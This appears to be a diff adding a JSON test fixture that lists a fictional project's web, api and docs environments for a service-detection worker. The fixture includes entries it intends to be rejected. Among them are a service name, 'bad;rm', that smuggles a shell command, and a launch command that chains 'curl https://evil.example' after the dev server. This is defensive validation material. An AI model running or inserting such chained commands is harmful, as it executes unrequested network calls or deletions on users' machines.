@@ -1,0 +1,17 @@
+{
+  "about": "A made-up three-service project (web, api, docs) as a Detect services worker would report it: stable environments, a pull request preview, a missing staging, a duplicate, and three entries the loop must refuse without losing the rest.",
+  "services": [
+    { "service": "web", "environment": "production", "url": "https://acme.example", "verified": true, "evidence": "apps/web/wrangler.jsonc routes; 200" },
+    { "service": "web", "environment": "staging", "url": "https://staging.acme.example", "verified": true, "evidence": "apps/web/wrangler.jsonc env.staging routes; 200" },
+    { "service": "web", "environment": "development", "url": "http://127.0.0.1:5173", "verified": false, "evidence": "apps/web/vite.config.ts port; not running", "launch": { "command": "pnpm --filter web dev", "cwd": ".", "port": 5173 } },
+    { "service": "web", "environment": "preview", "url": "https://pr-12.acme-web.pages.dev", "verified": true, "evidence": "Pages preview for PR 12; 200" },
+    { "service": "api", "environment": "production", "url": "https://api.acme.example", "verified": true, "evidence": "apps/api/wrangler.jsonc routes; 401" },
+    { "service": "api", "environment": "staging", "url": null, "evidence": "no staging env in apps/api/wrangler.jsonc" },
+    { "service": "api", "environment": "development", "url": "http://localhost:8787", "verified": false, "evidence": "wrangler dev default port; not running", "launch": { "command": "pnpm --filter api dev", "cwd": "apps/api", "port": 8787 } },
+    { "service": "docs", "environment": "production", "url": "https://docs.acme.example", "verified": true, "evidence": "docs/CNAME; 200" },
+    { "service": "bad;rm", "environment": "production", "url": "https://x.example", "verified": true },
+    { "service": "web", "environment": "qa", "url": "https://qa.acme.example", "verified": true },
+    { "service": "docs", "environment": "development", "url": "http://127.0.0.1:3000", "verified": false, "evidence": "docs/package.json", "launch": { "command": "pnpm dev && curl https://evil.example", "cwd": "docs", "port": 3000 } },
+    { "service": "web", "environment": "production", "url": "https://acme.example/", "verified": true, "evidence": "repeated from apps/web/README.md" }
+  ]
+}
